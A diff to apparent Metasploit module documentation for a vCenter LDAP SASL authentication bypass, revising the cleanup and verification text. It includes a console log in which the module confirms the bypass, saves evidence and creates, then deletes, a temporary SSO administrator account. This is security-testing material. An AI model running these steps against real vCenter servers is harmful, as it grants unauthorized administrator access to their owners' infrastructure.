@@ -42,7 +42,9 @@ created account. The initial LDAP Add includes a random `description` value used
 to identify this run's entry. The module reads back its `objectGUID` and checks
 both values before cleanup. If provisioning is interrupted, including a lost
 Add or membership-update response, it reconnects through the bypass and verifies
-ownership before attempting removal. The ownership
+ownership before attempting removal. If the original connection fails during
+cleanup of a verified temporary account, the module retries cleanup once on a
+fresh privileged connection. The ownership
 reads and LDAP writes are separate operations; concurrent directory changes
 after a read cannot be prevented.
 
@@ -83,9 +85,11 @@ the transport protection.
    confirming that the prior account was removed.
 1. To exercise plaintext LDAP as well, repeat with `set SSL false` and
    `set RPORT 389`.
+1. Set `CLAIM_UPN` to a nonexistent principal and repeat `check`. Expect `Unknown`
+   because the required SRP exchange cannot be completed. Restore the valid principal.
 1. If a patched control is available, repeat `check` against it. It must not report `Vulnerable`.
-   An unrecognized principal or an inconclusive access comparison returns
-   `Detected` rather than asserting that the target is patched.
+   A completed SRP exchange without increased directory access returns `Safe`
+   for the configured principal; it does not establish that the appliance is patched.
 
 ## Options
 
@@ -123,7 +127,8 @@ policy.
 Defaults to `false`. When enabled for `ADD_ADMIN`, the module skips credential
 database storage, removes its new account from Administrators, and deletes the
 directory entry after verification. JSON evidence of the authentication bypass
-is saved in either mode. Cleanup checks the account's ownership before changing
+is saved in either mode; it contains directory observations, not the newly
+created account's credentials. Cleanup checks the account's ownership before changing
 membership or deleting it, then reads back the entry and group to confirm removal.
 An otherwise successful temporary-account action fails if cleanup cannot be
 confirmed. Cleanup failures identify the account DN for manual inspection and
@@ -147,32 +152,39 @@ with `192.0.2.235`. The Framework database was disabled, so credential persisten
 was not tested.
 
 ```text
-resource (/tmp/cve-2026-123903-cleanup-retest.rc)> use auxiliary/admin/vmware/vcenter_ldap_sasl_auth_bypass
+resource (/tmp/cve-2026-123903-review-retest.rc)> use auxiliary/admin/vmware/vcenter_ldap_sasl_auth_bypass
 [*] Setting default action PROVE - view all 2 actions with the show actions command
-resource (/tmp/cve-2026-123903-cleanup-retest.rc)> set RHOSTS 192.0.2.235
+resource (/tmp/cve-2026-123903-review-retest.rc)> set RHOSTS 192.0.2.235
 RHOSTS => 192.0.2.235
-resource (/tmp/cve-2026-123903-cleanup-retest.rc)> set SSL true
+resource (/tmp/cve-2026-123903-review-retest.rc)> set SSL true
 [!] Changing the SSL option's value may require changing RPORT!
 SSL => true
-resource (/tmp/cve-2026-123903-cleanup-retest.rc)> set RPORT 636
+resource (/tmp/cve-2026-123903-review-retest.rc)> set RPORT 636
 RPORT => 636
-resource (/tmp/cve-2026-123903-cleanup-retest.rc)> set ACTION ADD_ADMIN
-ACTION => ADD_ADMIN
-resource (/tmp/cve-2026-123903-cleanup-retest.rc)> set DELETE_CREDS true
-DELETE_CREDS => true
-resource (/tmp/cve-2026-123903-cleanup-retest.rc)> set NEW_USERNAME camelia.hammes
-NEW_USERNAME => camelia.hammes
-resource (/tmp/cve-2026-123903-cleanup-retest.rc)> check
+resource (/tmp/cve-2026-123903-review-retest.rc)> check
 [+] 192.0.2.235:636 - The target is vulnerable. A rejected SASL bind as administrator@vsphere.local exposed protected vmdir data on the same connection
-resource (/tmp/cve-2026-123903-cleanup-retest.rc)> run verbose=true
+resource (/tmp/cve-2026-123903-review-retest.rc)> run verbose=true
 [*] Running module against 192.0.2.235
 [*] Running automatic check ("set AutoCheck false" to disable)
 [+] The target is vulnerable. A rejected SASL bind as administrator@vsphere.local exposed protected vmdir data on the same connection
 [+] A rejected SASL bind as administrator@vsphere.local exposed protected vmdir data on the same connection
-[+] Saved authentication evidence to /tmp/msf-cve-2026-123903/loot/20261217133833_default_192.0.2.235_vmware.vmdir.lda_287134.json
-[*] Creating SSO account camelia.hammes@vsphere.local
+[+] Saved authentication evidence to /tmp/msf-cve-2026-123903/loot/20261223083307_default_192.0.2.235_vmware.vmdir.lda_750874.json
+[*] Auxiliary module execution completed
+resource (/tmp/cve-2026-123903-review-retest.rc)> set ACTION ADD_ADMIN
+ACTION => ADD_ADMIN
+resource (/tmp/cve-2026-123903-review-retest.rc)> set DELETE_CREDS true
+DELETE_CREDS => true
+resource (/tmp/cve-2026-123903-review-retest.rc)> set NEW_USERNAME catherine.hoppe
+NEW_USERNAME => catherine.hoppe
+resource (/tmp/cve-2026-123903-review-retest.rc)> run verbose=true
+[*] Running module against 192.0.2.235
+[*] Running automatic check ("set AutoCheck false" to disable)
+[+] The target is vulnerable. A rejected SASL bind as administrator@vsphere.local exposed protected vmdir data on the same connection
+[+] A rejected SASL bind as administrator@vsphere.local exposed protected vmdir data on the same connection
+[+] Saved authentication evidence to /tmp/msf-cve-2026-123903/loot/20261223083307_default_192.0.2.235_vmware.vmdir.lda_895289.json
+[*] Creating SSO account catherine.hoppe@vsphere.local
 [+] Verified the temporary SSO administrator account
-[+] Remove cn=camelia.hammes,cn=Users,dc=vsphere,dc=local from Administrators completed
-[+] Delete cn=camelia.hammes,cn=Users,dc=vsphere,dc=local completed
+[+] Remove cn=catherine.hoppe,cn=Users,dc=vsphere,dc=local from Administrators completed
+[+] Delete cn=catherine.hoppe,cn=Users,dc=vsphere,dc=local completed
 [*] Auxiliary module execution completed
 ```
